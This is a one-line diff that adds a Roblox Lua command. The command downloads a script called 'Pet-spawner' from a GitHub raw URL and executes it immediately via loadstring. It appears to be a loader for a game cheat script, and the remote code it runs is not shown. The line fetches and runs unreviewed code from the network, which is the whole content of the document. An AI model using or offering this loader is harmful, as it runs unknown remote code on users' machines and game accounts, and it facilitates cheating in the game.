@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Sundaykalogeras/Bigg-comeback/refs/heads/main/Pet-spawner"))()
